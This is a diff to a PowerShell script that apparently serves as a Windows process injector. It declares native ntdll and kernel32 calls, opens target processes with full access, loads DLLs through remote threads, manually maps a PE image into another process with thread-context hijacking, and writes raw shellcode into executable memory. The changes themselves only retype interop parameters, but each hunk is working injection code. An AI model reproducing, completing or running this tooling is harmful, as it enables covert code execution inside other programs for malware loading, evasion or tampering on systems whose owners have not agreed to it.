@@ -321,19 +321,19 @@ try {
     }
 
     PI 'NtWriteVirtualMemory'    'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr],[Byte[]],[UIntPtr],[UIntPtr].MakeByRefType())
-    PI 'NtAllocateVirtualMemory' 'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr],[IntPtr].MakeByRefType(),[UInt32],[UInt32])
+    PI 'NtReadVirtualMemory'     'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr],[Byte[]],[UIntPtr],[UIntPtr].MakeByRefType())
+    PI 'NtAllocateVirtualMemory' 'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr],[IntPtr].MakeByRefType(),[IntPtr],[IntPtr])
     PI 'NtProtectVirtualMemory'  'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr].MakeByRefType(),[IntPtr],[IntPtr].MakeByRefType())
-    PI 'NtFreeVirtualMemory'     'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr],[IntPtr].MakeByRefType(),[UInt32])
-    PI 'NtCreateThreadEx'        'ntdll.dll' ([Int32]) @([IntPtr].MakeByRefType(),[UInt32],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[UInt32],[IntPtr],[IntPtr],[IntPtr],[IntPtr])
+    PI 'NtFreeVirtualMemory'     'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr].MakeByRefType(),[IntPtr])
+    PI 'NtCreateThreadEx'        'ntdll.dll' ([Int32]) @([IntPtr].MakeByRefType(),[IntPtr],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[IntPtr])
     PI 'NtClose'                 'ntdll.dll' ([Int32]) @([IntPtr])
     PI 'NtWaitForSingleObject'   'ntdll.dll' ([Int32]) @([IntPtr],[Bool],[IntPtr])
-    PI 'OpenProcess'             'kernel32.dll' ([IntPtr]) @([UInt32],[Bool],[UInt32])
+    PI 'OpenProcess'             'kernel32.dll' ([IntPtr]) @([IntPtr],[Bool],[IntPtr])
     PI 'FlushInstructionCache'   'kernel32.dll' ([Bool]) @([IntPtr],[IntPtr],[UIntPtr])
     PI 'LoadLibraryA'            'kernel32.dll' ([IntPtr]) @([string])
     PI 'GetProcAddress'          'kernel32.dll' ([IntPtr]) @([IntPtr],[IntPtr])
-    PI 'GetExitCodeThread'       'kernel32.dll' ([Bool]) @([IntPtr],[UInt32].MakeByRefType())
-    PI 'CreateRemoteThread'      'kernel32.dll' ([IntPtr]) @([IntPtr],[IntPtr],[UIntPtr],[IntPtr],[IntPtr],[UInt32],[UInt32].MakeByRefType())
-    PI 'NtReadVirtualMemory'     'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr],[Byte[]],[UIntPtr],[UIntPtr].MakeByRefType())
+    PI 'GetExitCodeThread'       'kernel32.dll' ([Bool]) @([IntPtr],[IntPtr].MakeByRefType())
+    PI 'CreateRemoteThread'      'kernel32.dll' ([IntPtr]) @([IntPtr],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[IntPtr].MakeByRefType())
 
     PI 'NtGetContextThread'      'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr])
     PI 'NtSetContextThread'      'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr])
@@ -411,7 +411,7 @@ function Alloc {
     param($nt, [IntPtr]$procHandle, [Int64]$size)
     $addr = [IntPtr]::Zero
     $sz = [IntPtr]$size
-    $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$addr, [IntPtr]::Zero, [ref]$sz, 0x3000, 0x04)
+    $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$addr, [IntPtr]::Zero, [ref]$sz, [IntPtr]0x3000, [IntPtr]0x04)
     if ($sts -ne 0) { throw "NtAllocateVirtualMemory(RW, $size) failed 0x$(($sts -band 0xFFFFFFFF).ToString('X'))" }
     return @($addr, $sz)
 }
@@ -443,12 +443,12 @@ function Preload {
             $bytes = [System.Text.Encoding]::ASCII.GetBytes($d + "`0")
             $remote = [IntPtr]::Zero
             $sz = [IntPtr]$bytes.Length
-            $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$remote, [IntPtr]::Zero, [ref]$sz, 0x3000, 0x04)
+            $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$remote, [IntPtr]::Zero, [ref]$sz, [IntPtr]0x3000, [IntPtr]0x04)
             if ($sts -ne 0) { continue }
             WMem $nt $procHandle $remote $bytes
 
-            $tid = [UInt32]0
-            $th = $nt::CreateRemoteThread($procHandle, [IntPtr]::Zero, [UIntPtr]::Zero, $lla, $remote, 0, [ref]$tid)
+            $tid = [IntPtr]::Zero
+            $th = $nt::CreateRemoteThread($procHandle, [IntPtr]::Zero, [IntPtr]::Zero, $lla, $remote, [IntPtr]::Zero, [ref]$tid)
             if ($th -ne [IntPtr]::Zero) {
                 $null = $nt::NtWaitForSingleObject($th, $false, [IntPtr]::Zero)
                 $null = $nt::NtClose($th)
@@ -464,7 +464,7 @@ function Stub {
     if ($script:stubPage -ne $null -and $script:stubPage -ne [IntPtr]::Zero) { return $script:stubPage }
     $addr = [IntPtr]::Zero
     $size = [IntPtr]0x1000
-    $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$addr, [IntPtr]::Zero, [ref]$size, 0x3000, 0x04)
+    $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$addr, [IntPtr]::Zero, [ref]$size, [IntPtr]0x3000, [IntPtr]0x04)
     if ($sts -ne 0) { throw "stub page alloc failed" }
     $script:stubPage = $addr
     $script:stubRx = $false
@@ -535,8 +535,8 @@ function Call {
     for ($attempt = 1; $attempt -le 5; $attempt++) {
         if (-not (Alive $nt $procHandle)) { throw "$Label : target process died before thread creation" }
         $th = [IntPtr]::Zero
-        $sts = $nt::NtCreateThreadEx([ref]$th, 0x1FFFFF, [IntPtr]::Zero, $procHandle, $stubAddr, [IntPtr]::Zero,
-            0, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero)
+        $sts = $nt::NtCreateThreadEx([ref]$th, [IntPtr]0x1FFFFF, [IntPtr]::Zero, $procHandle, $stubAddr, [IntPtr]::Zero,
+            [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero)
         if ($sts -eq 0 -and $th -ne [IntPtr]::Zero) {
             $null = $nt::NtWaitForSingleObject($th, $false, [IntPtr]::Zero)
             $null = $nt::NtClose($th)
@@ -568,16 +568,16 @@ function CallRet {
     PutStub $nt $procHandle $stubAddr $stub
 
     $th = [IntPtr]::Zero
-    $sts = $nt::NtCreateThreadEx([ref]$th, 0x1FFFFF, [IntPtr]::Zero, $procHandle, $stubAddr, [IntPtr]::Zero,
-        0, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero)
+    $sts = $nt::NtCreateThreadEx([ref]$th, [IntPtr]0x1FFFFF, [IntPtr]::Zero, $procHandle, $stubAddr, [IntPtr]::Zero,
+        [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero)
     if ($sts -ne 0 -or $th -eq [IntPtr]::Zero) { throw "$Label : thread creation failed" }
     $null = $nt::NtWaitForSingleObject($th, $false, [IntPtr]::Zero)
-    $code = [UInt32]0
+    $code = [IntPtr]::Zero
     $ok = $nt::GetExitCodeThread($th, [ref]$code)
     $null = $nt::NtClose($th)
     if (-not $ok) { throw "$Label : GetExitCodeThread failed" }
-    if ($code -eq 0xFFFFFFFF) { throw "$Label : call failed in target" }
-    return [Int64]$code
+    if ($code.ToInt64() -eq 0xFFFFFFFF) { throw "$Label : call failed in target" }
+    return $code.ToInt64()
 }
 
 function Run {
@@ -617,14 +617,14 @@ function Run {
     [byte[]]$thunkBytes = $thunk.ToArray()
     $thunkAddr = [IntPtr]::Zero
     $thunkSize = [IntPtr]$thunkBytes.Length
-    $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$thunkAddr, [IntPtr]::Zero, [ref]$thunkSize, 0x3000, 0x04)
+    $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$thunkAddr, [IntPtr]::Zero, [ref]$thunkSize, [IntPtr]0x3000, [IntPtr]0x04)
     if ($sts -ne 0) { throw "$Label : thunk alloc failed" }
     WMem $nt $procHandle $thunkAddr $thunkBytes
     Prot $nt $procHandle $thunkAddr $thunkBytes.Length 0x20
 
     $hThread = [IntPtr]::Zero
-    $sts = $nt::NtCreateThreadEx([ref]$hThread, 0x1FFFFF, [IntPtr]::Zero, $procHandle, $rtlUserThreadStart, [IntPtr]::Zero,
-        0x1, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero)
+    $sts = $nt::NtCreateThreadEx([ref]$hThread, [IntPtr]0x1FFFFF, [IntPtr]::Zero, $procHandle, $rtlUserThreadStart, [IntPtr]::Zero,
+        [IntPtr]0x1, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero, [IntPtr]::Zero)
     if ($sts -ne 0 -or $hThread -eq [IntPtr]::Zero) { throw "$Label : NtCreateThreadEx failed 0x$(($sts -band 0xFFFFFFFF).ToString('X'))" }
 
     $ctxSize = 1232
@@ -884,7 +884,7 @@ function Map {
 
                 $tlsBlock = [IntPtr]::Zero
                 $blockSize = [IntPtr]($dataLen + $zeroFill)
-                $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$tlsBlock, [IntPtr]::Zero, [ref]$blockSize, 0x3000, 0x04)
+                $sts = $nt::NtAllocateVirtualMemory($procHandle, [ref]$tlsBlock, [IntPtr]::Zero, [ref]$blockSize, [IntPtr]0x3000, [IntPtr]0x04)
                 if ($sts -eq 0) {
                     if ($dataLen -gt 0) {
                         $tpl = New-Object byte[] $dataLen
@@ -906,8 +906,8 @@ function Map {
 
     if ($script:stubPage -ne $null -and $script:stubPage -ne [IntPtr]::Zero) {
         $a = $script:stubPage
-        $s = [IntPtr]0
-        $null = $nt::NtFreeVirtualMemory($procHandle, [ref]$a, [ref]$s, 0x8000)
+        $s = [IntPtr]::Zero
+        $null = $nt::NtFreeVirtualMemory($procHandle, [ref]$a, [ref]$s, [IntPtr]0x8000)
         $script:stubPage = [IntPtr]::Zero
         $script:stubRx   = $false
     }
@@ -915,7 +915,7 @@ function Map {
     if ($SeedNullGlobals -and $SeedGlobalRvas.Count -gt 0) {
         $scratch = [IntPtr]::Zero
         $scratchSize = [IntPtr]0x4000
-        $st = $nt::NtAllocateVirtualMemory($procHandle, [ref]$scratch, [IntPtr]::Zero, [ref]$scratchSize, 0x3000, 0x04)
+        $st = $nt::NtAllocateVirtualMemory($procHandle, [ref]$scratch, [IntPtr]::Zero, [ref]$scratchSize, [IntPtr]0x3000, [IntPtr]0x04)
         if ($st -eq 0) {
             WMem $nt $procHandle $scratch (New-Object byte[] 0x4000)
             foreach ($rva in $SeedGlobalRvas) {
@@ -983,7 +983,7 @@ function Open {
     }
     if (-not $proc) { Log "Failed to find $(Nice $name)" "Error"; return $null }
 
-    $full = $nt::OpenProcess(0x1F0FFF, $false, $proc.Id)
+    $full = $nt::OpenProcess([IntPtr]0x1F0FFF, $false, [IntPtr]$proc.Id)
     $err  = [Runtime.InteropServices.Marshal]::GetLastWin32Error()
     if ($full -eq [IntPtr]::Zero) {
         Log "Cannot open $(Nice $name): win32 error $err" "Error"
@@ -1014,7 +1014,7 @@ try {
         Log "Payload is raw shellcode - injecting directly..." "Info"
         $addr = [IntPtr]::Zero
         $size = [IntPtr]($payloadBytes.Length + 0x200000)
-        $sts = $nativeType::NtAllocateVirtualMemory($h, [ref]$addr, [IntPtr]::Zero, [ref]$size, 0x3000, 0x40)
+        $sts = $nativeType::NtAllocateVirtualMemory($h, [ref]$addr, [IntPtr]::Zero, [ref]$size, [IntPtr]0x3000, [IntPtr]0x40)
         if ($sts -ne 0) { throw "allocation failed" }
         WMem $nativeType $h $addr $payloadBytes
         $null = $nativeType::FlushInstructionCache($h, $addr, [UIntPtr]::new($payloadBytes.Length))
